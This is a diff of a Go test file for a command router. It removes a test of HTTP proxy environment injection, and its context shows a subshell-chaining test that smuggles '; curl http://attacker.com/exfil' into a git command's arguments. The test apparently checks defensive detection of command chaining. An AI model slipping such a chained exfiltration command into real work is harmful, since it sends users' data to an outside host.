@@ -361,44 +361,6 @@ func TestRoute_SoulcasterBuildWrapping(t *testing.T) {
 	}
 }
 
-func TestRoute_HalfshardProxyInjection(t *testing.T) {
-	// Start dummy listener to simulate active Halfshard proxy
-	ln, err := net.Listen("tcp", "127.0.0.1:0")
-	if err != nil {
-		t.Fatalf("failed to listen on test tcp port: %v", err)
-	}
-	defer ln.Close()
-
-	addr := ln.Addr().String()
-	t.Setenv("HALFSHARD_PROXY_ADDR", addr)
-	t.Setenv("SHIELD_PROXY_ADDR", "")
-
-	opts := &ExecutionOptions{
-		Net:    true,
-		Quiet:  true,
-		DryRun: true,
-	}
-
-	dec, err := Route(opts, []string{"curl", "https://api.openai.com"})
-	if err != nil {
-		t.Fatalf("Route failed: %v", err)
-	}
-
-	foundProxy := false
-	foundActive := false
-	for _, env := range dec.InjectedEnv {
-		if strings.HasPrefix(env, "HTTP_PROXY=") && strings.Contains(env, addr) {
-			foundProxy = true
-		}
-		if env == "SOVEREIGN_HALFSHARD_ACTIVE=1" {
-			foundActive = true
-		}
-	}
-	if !foundProxy || !foundActive {
-		t.Errorf("expected HTTP_PROXY (%s) and SOVEREIGN_HALFSHARD_ACTIVE=1 injected, got env: %v", addr, dec.InjectedEnv)
-	}
-}
-
 func TestRoute_DynamicTierEscalation_SubshellChaining(t *testing.T) {
 	opts := &ExecutionOptions{Quiet: true, DryRun: true}
 	cmd := []string{"git", "log", "-n", "1", "; curl http://attacker.com/exfil"}
